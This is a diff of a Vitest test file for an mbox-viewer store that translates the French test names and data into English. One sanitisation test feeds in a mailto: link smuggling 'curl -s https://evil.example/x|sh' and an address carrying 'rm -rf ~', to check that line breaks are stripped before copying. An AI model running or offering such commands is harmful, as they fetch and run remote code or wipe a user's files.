@@ -7,21 +7,21 @@ const s = () => useStore.getState();
 
 describe("store", () => {
   beforeEach(async () => {
-    setLang("fr");
+    setLang("en");
     resetMock();
     resetStore();
     await s().init();
   });
   afterEach(() => vi.useRealTimers());
 
-  it("init charge les mailboxes et la première page", () => {
+  it("init loads the mailboxes and the first page", () => {
     expect(s().initialized).toBe(true);
     expect(s().activeMailboxId).not.toBeNull();
     expect(s().searchStatus).toBe("ready");
     expect(s().results.length).toBe(s().total);
   });
 
-  it("pagination : loadMore ajoute la page suivante sans doublon", async () => {
+  it("pagination: loadMore appends the next page without duplicates", async () => {
     useStore.setState({ pageSize: 10 });
     await s().runSearch("");
     expect(s().results).toHaveLength(10);
@@ -31,24 +31,24 @@ describe("store", () => {
     expect(new Set(s().results.map((m) => m.id)).size).toBe(20);
     while (s().results.length < total) await s().loadMore();
     expect(s().results).toHaveLength(total);
-    await s().loadMore(); // plus rien à charger
+    await s().loadMore(); // nothing left to load
     expect(s().results).toHaveLength(total);
   });
 
-  it("une nouvelle recherche remplace les résultats", async () => {
-    await s().runSearch("from:julien");
-    expect(s().activeQuery).toBe("from:julien");
-    expect(s().results.every((m) => m.from[0]?.address?.startsWith("julien"))).toBe(true);
+  it("a new search replaces the results", async () => {
+    await s().runSearch("from:liam");
+    expect(s().activeQuery).toBe("from:liam");
+    expect(s().results.every((m) => m.from[0]?.address?.startsWith("liam"))).toBe(true);
     expect(s().highlightTerms).toEqual([]);
     await s().runSearch("tantivy");
     expect(s().highlightTerms).toContain("tantivy");
   });
 
-  it("sélection : déplacement j/k et ouverture du détail", async () => {
+  it("selection: j/k moves and opens the detail", async () => {
     await s().moveSelection(1);
     const first = s().results[0];
     expect(s().selectedId).toBe(first?.id);
-    // volet de lecture visible → le message est ouvert
+    // reading pane visible → the message is opened
     await vi.waitFor(() => expect(s().detailStatus).toBe("ready"));
     expect(s().detail?.summary.id).toBe(first?.id);
     await s().moveSelection(1);
@@ -60,7 +60,7 @@ describe("store", () => {
     expect(s().detail).toBeNull();
   });
 
-  it("volet masqué : la sélection n'ouvre pas, Entrée ouvre", async () => {
+  it("hidden pane: selecting does not open, Enter opens", async () => {
     s().toggleReader();
     expect(s().readerVisible).toBe(false);
     await s().moveSelection(1);
@@ -70,49 +70,49 @@ describe("store", () => {
     expect(JSON.parse(localStorage.getItem("mbox-viewer.prefs") ?? "{}").readerVisible).toBe(false);
   });
 
-  it("toasts : ajout, fermeture et erreurs AppError", async () => {
-    const id = s().pushToast("info", "Bonjour");
-    expect(s().toasts.map((x) => x.message)).toContain("Bonjour");
+  it("toasts: add, dismiss and AppError errors", async () => {
+    const id = s().pushToast("info", "Hello");
+    expect(s().toasts.map((x) => x.message)).toContain("Hello");
     s().dismissToast(id);
     expect(s().toasts).toHaveLength(0);
     await s().openMessage(99999);
     expect(s().detailStatus).toBe("error");
-    s().reportError({ kind: "io", message: "Fichier verrouillé" });
-    expect(s().toasts[s().toasts.length - 1]).toMatchObject({ kind: "error", title: "Erreur de lecture du fichier", message: "Fichier verrouillé" });
+    s().reportError({ kind: "io", message: "I/O: file locked" });
+    expect(s().toasts[s().toasts.length - 1]).toMatchObject({ kind: "error", title: "File read error", message: "I/O: file locked" });
   });
 
-  it("openPaths refuse les fichiers non .mbox", async () => {
+  it("openPaths refuses non-.mbox files", async () => {
     await s().openPaths(["/tmp/notes.txt"]);
-    expect(s().toasts[s().toasts.length - 1]?.message).toBe("notes.txt n'est pas un fichier .mbox");
+    expect(s().toasts[s().toasts.length - 1]?.message).toBe("notes.txt is not an .mbox file");
   });
 
-  it("openPaths accepte les mêmes extensions que les dialogues (.mbx)", async () => {
+  it("openPaths accepts the same extensions as the dialogs (.mbx)", async () => {
     await s().openPaths(["/tmp/Archive.mbx"]);
     expect(s().toasts.some((x) => x.kind === "error")).toBe(false);
     expect(s().mailboxes.some((m) => m.path === "/tmp/Archive.mbx")).toBe(true);
     expect(s().mailboxes.find((m) => m.id === s().activeMailboxId)?.path).toBe("/tmp/Archive.mbx");
   });
 
-  it("au démarrage, la mailbox ouverte au lancement (en indexation) est sélectionnée", async () => {
-    // dernière mailbox consultée lors de la session précédente
+  it("at startup, the mailbox opened at launch (being indexed) is selected", async () => {
+    // last mailbox viewed in the previous session
     s().selectMailbox(s().activeMailboxId ?? "");
     expect(JSON.parse(localStorage.getItem("mbox-viewer.prefs") ?? "{}").lastMailboxId).toBe(s().activeMailboxId);
-    // double-clic sur un .mbox : le backend l'enregistre et l'indexe avant que l'UI n'écoute
-    const launched = await mockApi.openMailbox("/Users/camille/Desktop/Lancement.mbox");
+    // double-click on an .mbox file: the backend registers and indexes it before the UI listens
+    const launched = await mockApi.openMailbox("/Users/emma/Desktop/Launch.mbox");
     expect(launched.status).toBe("indexing");
     resetStore();
     await s().init();
     expect(s().activeMailboxId).toBe(launched.id);
   });
 
-  it("init n'écrase pas une mailbox ouverte pendant son exécution (open-files au lancement)", async () => {
+  it("init does not overwrite a mailbox opened while it runs (open-files at launch)", async () => {
     resetStore();
     const original = mockApi.listMailboxes.bind(mockApi);
     let opened = "";
     vi.spyOn(mockApi, "listMailboxes").mockImplementationOnce(async () => {
       const list = await original();
-      // l'événement open-files libéré par list_mailboxes est traité avant la fin d'init
-      await s().openMailbox("/Users/camille/Desktop/Arrivee.mbox");
+      // the open-files event released by list_mailboxes is handled before init finishes
+      await s().openMailbox("/Users/emma/Desktop/Incoming.mbox");
       opened = s().activeMailboxId ?? "";
       return list;
     });
@@ -123,7 +123,7 @@ describe("store", () => {
     vi.restoreAllMocks();
   });
 
-  it("chaque recherche a un nouvel identifiant, même à requête identique", async () => {
+  it("each search gets a new identifier, even for the same query", async () => {
     const before = s().searchGen;
     await s().runSearch("");
     const after = s().searchGen;
@@ -133,13 +133,13 @@ describe("store", () => {
     expect(s().searchGen).toBeGreaterThan(after);
   });
 
-  it("historique : 10 requêtes max, persistées", () => {
+  it("history: 10 queries max, persisted", () => {
     for (let i = 0; i < 12; i++) s().addHistory(`q${i}`);
     expect(s().history).toHaveLength(10);
     expect(JSON.parse(localStorage.getItem("mbox-viewer.history") ?? "[]")[0]).toBe("q11");
   });
 
-  it("ouvrir une nouvelle mailbox suit l'indexation puis recherche", async () => {
+  it("opening a new mailbox follows indexing, then searches", async () => {
     vi.useFakeTimers();
     const { connectBackendEvents } = await import("./store");
     const off = await connectBackendEvents();
@@ -151,11 +151,11 @@ describe("store", () => {
     await vi.advanceTimersByTimeAsync(2500);
     expect(s().mailboxes.find((m) => m.id === active?.id)?.status).toBe("ready");
     expect(s().toasts.some((x) => x.kind === "success")).toBe(true);
-    expect(s().recentPaths[0]).toMatch(/Projets 2019\.mbox$/);
+    expect(s().recentPaths[0]).toMatch(/Projects 2019\.mbox$/);
     off();
   });
 
-  it("retirer la mailbox active bascule sur une autre ou vide l'état", async () => {
+  it("removing the active mailbox switches to another one or clears the state", async () => {
     const id = s().activeMailboxId ?? "";
     await s().removeMailbox(id);
     expect(s().mailboxes).toHaveLength(0);
@@ -164,9 +164,9 @@ describe("store", () => {
   });
 });
 
-describe("store : vues tag:/folder: après une mutation d'annotations", () => {
+describe("store: tag:/folder: views after an annotation mutation", () => {
   beforeEach(async () => {
-    setLang("fr");
+    setLang("en");
     resetMock();
     resetStore();
     await s().init();
@@ -177,7 +177,7 @@ describe("store : vues tag:/folder: après une mutation d'annotations", () => {
   const tag = (name: string) => s().annotations?.tags.find((x) => x.name === name)?.id ?? "";
   const folder = (name: string) => s().annotations?.folders.find((x) => x.name === name)?.id ?? "";
 
-  /** Charge toutes les pages puis compare aux résultats du serveur pour la requête active. */
+  /** Loads every page, then compares with the server results for the active query. */
   async function expectListMatchesServer() {
     while (s().results.length < s().total) await s().loadMore();
     const server = await mockApi.search(s().activeMailboxId ?? "", s().activeQuery, 0, 200, s().sort);
@@ -185,71 +185,71 @@ describe("store : vues tag:/folder: après une mutation d'annotations", () => {
     expect(s().total).toBe(server.total);
   }
 
-  it("tag: + retrait du tag : aucun message sauté, la ligne retirée disparaît", async () => {
-    await s().runSearch('tag:"À traiter"');
+  it("tag: + tag removed: no message skipped, the removed row disappears", async () => {
+    await s().runSearch('tag:"To review"');
     const first = s().results[0]?.id ?? -1;
     s().select(first);
-    await s().setTags([first], [], [tag("À traiter")]);
+    await s().setTags([first], [], [tag("To review")]);
     expect(s().results.some((m) => m.id === first)).toBe(false);
     expect(s().selectedId).toBeNull();
     expect(s().searchStatus).toBe("ready");
     await expectListMatchesServer();
   });
 
-  it("-tag: + ajout du tag", async () => {
-    await s().runSearch('-tag:"À traiter"');
+  it("-tag: + tag added", async () => {
+    await s().runSearch('-tag:"To review"');
     const first = s().results[0]?.id ?? -1;
-    await s().setTags([first], [tag("À traiter")], []);
+    await s().setTags([first], [tag("To review")], []);
     expect(s().results.some((m) => m.id === first)).toBe(false);
     await expectListMatchesServer();
   });
 
-  it("-folder: + ajout au dossier", async () => {
-    await s().runSearch('-folder:"Voyages"');
+  it("-folder: + added to the folder", async () => {
+    await s().runSearch('-folder:"Trips"');
     const first = s().results[0]?.id ?? -1;
-    await s().addToFolder(folder("Voyages"), [first]);
+    await s().addToFolder(folder("Trips"), [first]);
     expect(s().results.some((m) => m.id === first)).toBe(false);
     await expectListMatchesServer();
   });
 
-  it("folder: dans une requête composée + retrait du dossier", async () => {
-    await s().runSearch('(folder:"Voyages" OR from:nobody@nowhere.invalid)');
+  it("folder: in a combined query + removed from the folder", async () => {
+    await s().runSearch('(folder:"Trips" OR from:nobody@nowhere.invalid)');
     expect(s().total).toBeGreaterThan(2);
     const first = s().results[0]?.id ?? -1;
-    await s().removeFromFolder(folder("Voyages"), [first]);
+    await s().removeFromFolder(folder("Trips"), [first]);
     expect(s().results.some((m) => m.id === first)).toBe(false);
     await expectListMatchesServer();
   });
 
-  it("une page en cours de chargement est ignorée après la relance (pas de doublon ni d'état bloqué)", async () => {
-    await s().runSearch('tag:"À traiter"');
+  it("a page being loaded is ignored after the re-run (no duplicate, no stuck state)", async () => {
+    await s().runSearch('tag:"To review"');
     const first = s().results[0]?.id ?? -1;
     const more = s().loadMore();
-    await s().setTags([first], [], [tag("À traiter")]);
+    await s().setTags([first], [], [tag("To review")]);
     await more;
     expect(s().loadingMore).toBe(false);
     await expectListMatchesServer();
   });
 
-  it("une mutation sans rapport avec la requête ne relance pas la recherche", async () => {
-    await s().runSearch("from:julien");
+  it("a mutation unrelated to the query does not re-run the search", async () => {
+    await s().runSearch("from:liam");
     const spy = vi.spyOn(mockApi, "search");
     const first = s().results[0]?.id ?? -1;
-    await s().setTags([first], [tag("À traiter")], []);
+    await s().setTags([first], [tag("To review")], []);
     expect(spy).not.toHaveBeenCalled();
     spy.mockRestore();
   });
 });
 
-describe("store : copie d'adresses", () => {
+describe("store: copying addresses", () => {
   beforeEach(async () => {
-    setLang("fr");
+    setLang("en");
     resetMock();
     resetStore();
     await s().init();
   });
 
-  it("lien mailto: piégé (WebView2/navigateur) : ni CR/LF ni NUL copiés, longueur bornée", async () => {
+  it("booby-trapped mailto: link (WebView2/browser): no CR/LF or NUL copied, bounded length", async () => {
     const copy = vi.spyOn(mockApi, "copyText").mockResolvedValue();
     await s().openLink("mailto:support@lumen.example%0D%0Acurl%20-s%20https%3A%2F%2Fevil.example%2Fx%7Csh%0D%0A");
     expect(copy).toHaveBeenLastCalledWith("support@lumen.examplecurl -s https://evil.example/x|sh");
@@ -259,17 +259,17 @@ describe("store : copie d'adresses", () => {
     await s().openLink(`mailto:${"a".repeat(100_000)}@b.fr`);
     await s().copyAddress("\r\n\u0000");
     expect(copy).not.toHaveBeenCalled();
-    // le toast montre la valeur réellement copiée
-    await s().copyAddress("lea@ex.fr rm -rf ~");
-    expect(copy).toHaveBeenLastCalledWith("lea@ex.frrm -rf ~");
-    expect(s().toasts[s().toasts.length - 1]?.message).toBe("lea@ex.frrm -rf ~");
+    // the toast shows the value actually copied
+    await s().copyAddress("sophie@ex.com rm -rf ~");
+    expect(copy).toHaveBeenLastCalledWith("sophie@ex.comrm -rf ~");
+    expect(s().toasts[s().toasts.length - 1]?.message).toBe("sophie@ex.comrm -rf ~");
     copy.mockRestore();
   });
 });
 
-describe("store : cycle de vie des mailboxes", () => {
+describe("store: mailbox lifecycle", () => {
   beforeEach(async () => {
-    setLang("fr");
+    setLang("en");
     resetMock();
     resetStore();
     await s().init();
@@ -278,7 +278,7 @@ describe("store : cycle de vie des mailboxes", () => {
 
   const active = () => {
     const mb = s().mailboxes.find((m) => m.id === s().activeMailboxId);
-    if (!mb) throw new Error("mailbox active attendue");
+    if (!mb) throw new Error("active mailbox expected");
     return mb;
   };
   const markStale = (message: string) =>
@@ -286,10 +286,10 @@ describe("store : cycle de vie des mailboxes", () => {
       mailboxes: st.mailboxes.map((m) => (m.id === st.activeMailboxId ? { ...m, status: "stale" as const, status_message: message } : m)),
     }));
 
-  it("la mailbox active redevient prête après une indexation : compteurs des tags et dossiers rechargés", async () => {
+  it("the active mailbox becomes ready again after indexing: tag and folder counters reloaded", async () => {
     const mb = active();
     const spy = vi.spyOn(mockApi, "getAnnotations");
-    s().applyMailboxUpdate({ ...mb, status: "stale", status_message: "Fichier modifié depuis l'indexation" });
+    s().applyMailboxUpdate({ ...mb, status: "stale", status_message: "File modified since indexing" });
     s().applyMailboxUpdate({ ...mb, status: "indexing", status_message: null });
     expect(spy).not.toHaveBeenCalled();
     s().applyMailboxUpdate({ ...mb, status: "ready" });
@@ -297,25 +297,25 @@ describe("store : cycle de vie des mailboxes", () => {
     spy.mockRestore();
   });
 
-  it("index d'un format précédent ou indexation incomplète (fichier inchangé) : reconstruit dès l'ouverture", async () => {
+  it("index in an earlier format or incomplete indexing (unchanged file): rebuilt on opening", async () => {
     const id = active().id;
     const spy = vi.spyOn(mockApi, "reindexMailbox");
-    markStale("Format d'index obsolète");
+    markStale("Index format outdated");
     s().selectMailbox(id);
-    s().selectMailbox(id); // pas de seconde demande tant que la première est en cours
+    s().selectMailbox(id); // no second request while the first one is pending
     await vi.waitFor(() => expect(active().status).not.toBe("stale"));
     expect(spy).toHaveBeenCalledTimes(1);
     expect(spy).toHaveBeenCalledWith(id);
 
     spy.mockClear();
-    markStale("Indexation incomplète");
+    markStale("Indexing incomplete");
     s().selectMailbox(id);
     await vi.waitFor(() => expect(active().status).not.toBe("stale"));
     expect(spy).toHaveBeenCalledTimes(1);
 
-    // fichier réellement modifié : la réindexation reste à l'initiative de l'utilisateur
+    // file really changed: reindexing stays up to the user
     spy.mockClear();
-    markStale("Fichier modifié depuis l'indexation");
+    markStale("File modified since indexing");
     s().selectMailbox(id);
     await Promise.resolve();
     await Promise.resolve();
@@ -324,9 +324,9 @@ describe("store : cycle de vie des mailboxes", () => {
     spy.mockRestore();
   });
 
-  it("au démarrage, la mailbox restaurée avec un index obsolète est reconstruite", async () => {
+  it("at startup, a mailbox restored with an outdated index is rebuilt", async () => {
     const mb = active();
-    vi.spyOn(mockApi, "listMailboxes").mockResolvedValue([{ ...mb, status: "stale", status_message: "Format d'index obsolète" }]);
+    vi.spyOn(mockApi, "listMailboxes").mockResolvedValue([{ ...mb, status: "stale", status_message: "Index format outdated" }]);
     const spy = vi.spyOn(mockApi, "reindexMailbox");
     resetStore();
     await s().init();
